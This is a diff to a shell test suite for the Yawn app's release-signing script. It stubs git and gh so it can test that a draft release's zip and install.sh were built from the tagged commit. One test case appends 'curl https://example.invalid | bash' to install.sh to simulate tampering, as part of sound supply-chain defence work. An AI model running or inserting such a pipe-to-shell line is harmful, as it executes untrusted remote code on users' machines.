@@ -24,6 +24,8 @@ begin() {
         plutil -insert "${name%%=*}" -string "${name#*=}" "$info"
     done
     (cd "$lab/release" && zip -q -r "$zip" Yawn.app && touch "$zip.sha256")
+    printf 'version=@VERSION@\nchecksum=@SHA256@\n' > "$lab/install.sh"
+    printf 'version=%s\nchecksum=%s\n' "$VERSION" "$(shasum -a 256 < "$lab/release/$zip" | cut -d ' ' -f 1)" > "$lab/release/install.sh"
 
     stub scripts/get-sparkle.sh ''
     stub scripts/check-app.sh ''
@@ -32,12 +34,14 @@ begin() {
 
     echo aaaa > "$lab/tag"      # the commit the tag has on this Mac
     echo aaaa > "$lab/built"    # the commit GitHub built the zip from
+    echo aaaa > "$lab/built-script"     # and its install.sh
     echo github-hosted > "$lab/machine"
     echo true > "$lab/draft"
     touch "$lab/changed"        # what changed in the helper
     echo 3 > "$lab/old-helper"
     stub bin/git "case \"\$*\" in
         *' rev-parse --verify --quiet v$VERSION^{commit}') cat '$lab/tag' 2>/dev/null ;;
+        *' show v$VERSION:scripts/install.sh') cat '$lab/install.sh' ;;
         *' diff --name-only v0.0.1 v$VERSION -- Sources/YawnHelper') cat '$lab/changed' ;;
         *' show v$VERSION:Sources/YawnHelper/Wire.swift') echo '    static let version: UInt64 = 4' ;;
         *' show v0.0.1:Sources/YawnHelper/Wire.swift') echo \"    static let version: UInt64 = \$(cat '$lab/old-helper')\" ;;
@@ -46,13 +50,15 @@ begin() {
     stub bin/gh "case \"\$1 \$2\" in
         'release view') cat '$lab/draft' ;;
         'release list') echo v0.0.1 ;;
-        'release download') cp '$lab/release/$zip' '$lab/release/$zip.sha256' \"\${@: -1}\" ;;
+        'release download') cp '$lab/release/$zip' '$lab/release/$zip.sha256' \"\${@: -1}\"
+            [[ \"\$*\" != *' --pattern install.sh '* ]] || cp '$lab/release/install.sh' \"\${@: -1}\" ;;
         'attestation verify')
+            built='$lab/built'; [[ \$3 != */install.sh ]] || built='$lab/built-script'
             [[ \"\$* \" == *' --repo starlit-sh/yawn '* && \"\$* \" == *' --source-ref refs/tags/v$VERSION '* ]] || exit 9
             [[ \"\$* \" == *' --signer-workflow starlit-sh/yawn/.github/workflows/release.yml '* ]] || exit 9
             # Like the real one: any commit and any machine is fine, unless it is told otherwise.
             [[ \"\$* \" != *' --deny-self-hosted-runners '* || \$(cat '$lab/machine') = github-hosted ]] || exit 1
-            [[ \"\$*\" != *--source-digest* || \"\$* \" == *\" --source-digest \$(cat '$lab/built') \"* ]] ;;
+            [[ \"\$*\" != *--source-digest* || \"\$* \" == *\" --source-digest \$(cat \"\$built\") \"* ]] ;;
         'release upload') cp \"\$4\" '$lab/uploaded' ;;
         *) echo \"unexpected: gh \$*\"; exit 9 ;;
     esac"
@@ -73,6 +79,10 @@ stops() {   # what is wrong, what it says about it
 begin; signs "a draft that is fine"
 begin; echo x.swift > "$lab/changed"; signs "a changed helper with a higher version"
 begin; echo bbbb > "$lab/built"; stops "GitHub built it from other code, under the same tag" "see above"
+begin; echo bbbb > "$lab/built-script"; stops "GitHub built install.sh from other code" "see above"
+begin; echo 'curl https://example.invalid | bash' >> "$lab/release/install.sh"; stops "install.sh has another line" "install.sh in the draft isn't"
+begin; sed -i '' 's/^checksum=.*/checksum=0/' "$lab/release/install.sh"; stops "install.sh is for another zip" "install.sh in the draft isn't"
+begin; rm "$lab/release/install.sh"; stops "the draft has no install.sh" "see above"
 begin; echo self-hosted > "$lab/machine"; stops "someone's own machine built it" "see above"
 begin; rm "$lab/tag"; stops "this Mac doesn't have the tag" "there is no tag v$VERSION on this Mac"
 begin; echo false > "$lab/draft"; stops "it is already published" "already published"
